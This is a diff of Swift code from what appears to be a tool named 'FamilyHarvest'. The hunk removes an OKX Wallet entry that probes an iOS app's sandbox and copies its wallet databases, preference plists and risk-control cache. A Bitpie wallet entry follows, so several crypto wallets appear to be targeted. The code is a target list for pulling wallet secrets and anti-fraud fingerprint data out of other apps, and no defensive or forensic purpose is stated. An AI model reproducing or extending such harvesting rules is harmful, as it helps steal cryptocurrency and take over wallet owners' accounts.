@@ -231,33 +231,6 @@ enum FamilyHarvest {
             requiredGroups: ["store": "persistStore/persist-*"]
         ),
         Family(
-            key: "okx",
-            label: "OKX Wallet",
-            // Step149：真机 bundle 是 com.okex.OKExAppstoreFull（旧值 com.okex.wallet 不在 targets 里）。
-            bundleID: "com.okex.OKExAppstoreFull",
-            probes: [
-                Probe(dir: "Library/Preferences", pattern: "com.okex.okexappstorefull.plist"),
-                Probe(dir: "Library/Preferences", pattern: "com.okx.wallet.plist"),
-                Probe(dir: "Documents", pattern: "com.okex.grafana.db", note: "OKX 真机落盘物"),
-                Probe(dir: "Documents", pattern: "000refusewalletdbdelete", note: "OKX 钱包库保护目录"),
-                Probe(dir: "Library/Caches", pattern: "okfriskcontrol", note: "OKX 风控库"),
-                Probe(dir: "Documents", pattern: "wallet_coinmeta"),
-                Probe(dir: "Documents", pattern: "wallet")
-            ],
-            copies: [
-                Copy(path: "Documents/wallet_coinMeta", isDirectory: false, namePrefix: nil, required: false, group: "walletdb"),
-                Copy(path: "Documents/wallet", isDirectory: false, namePrefix: nil, required: false, group: "walletdb"),
-                Copy(path: "Documents/com.okex.grafana.db", isDirectory: false, namePrefix: nil, required: false, group: "walletdb"),
-                Copy(path: "Documents/000RefuseWalletDBDelete", isDirectory: true, namePrefix: nil, required: false, group: "walletdb"),
-                Copy(path: "Library/Caches/OKFRiskControl", isDirectory: true, namePrefix: nil, required: false, group: "walletdb"),
-                Copy(path: "Library/Application Support/com.okex.OKExAppstoreFull/wallet_coinMeta", isDirectory: false, namePrefix: nil, required: false, group: "walletdb"),
-                Copy(path: "Library/Preferences/com.okex.OKExAppstoreFull.plist", isDirectory: false, namePrefix: nil, required: false),
-                Copy(path: "Library/Preferences/com.okx.wallet.plist", isDirectory: false, namePrefix: nil, required: false)
-            ],
-            evidence: "com.okex.grafana.db / 000RefuseWalletDBDelete / OKFRiskControl",
-            requiredGroups: ["walletdb": "wallet_coinMeta / grafana.db / 000RefuseWalletDBDelete"]
-        ),
-        Family(
             key: "bitpie",
             label: "Bitpie",
             bundleID: "com.bitpie.wallet",
